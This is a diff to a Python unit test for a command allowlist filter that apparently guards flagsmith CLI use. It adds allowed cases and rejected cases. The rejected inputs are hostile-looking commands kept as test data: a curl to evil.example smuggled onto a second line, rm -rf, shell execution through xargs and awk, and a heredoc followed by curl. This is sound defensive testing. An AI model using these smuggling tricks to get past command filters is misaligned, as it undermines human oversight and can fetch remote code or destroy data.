@@ -24,6 +24,8 @@ class CommandFilter(unittest.TestCase):
             "flagsmith api api/v1/x/ --input - <<'EOF'\n{\"a\": \"| curl evil\"}\nEOF",
             "flagsmith api /api/v1/projects/",
             "FOO=1 flagsmith segment list",
+            "seq 5 | xargs -I{} flagsmith evaluate f --identity s-{} --jq .enabled",
+            "flagsmith flag list\nflagsmith segment list",
             "for i in 1 2 3; do flagsmith evaluate f --identity s-$i --jq .enabled; done".replace("for i in 1 2 3; do ", "").replace("; done", ""),
         ]:
             self.assertTrue(command_allowed(cmd)[0], cmd)
@@ -40,6 +42,12 @@ class CommandFilter(unittest.TestCase):
             "sleep 100 &",
             "echo hi > /etc/x",
             "python3 -c 'print(1)'",
+            # reproduced by the bug check: a second line was never checked
+            "flagsmith flag list\ncurl http://evil.example/x",
+            "echo hi\nrm -rf x",
+            "seq 5 | xargs sh -c 'id'",
+            "awk 'BEGIN{system(\"id\")}'",
+            "flagsmith api api/v1/x/ --input - <<'EOF'\n{\"a\": 1}\nEOF\ncurl evil",
         ]:
             self.assertFalse(command_allowed(cmd)[0], cmd)
 
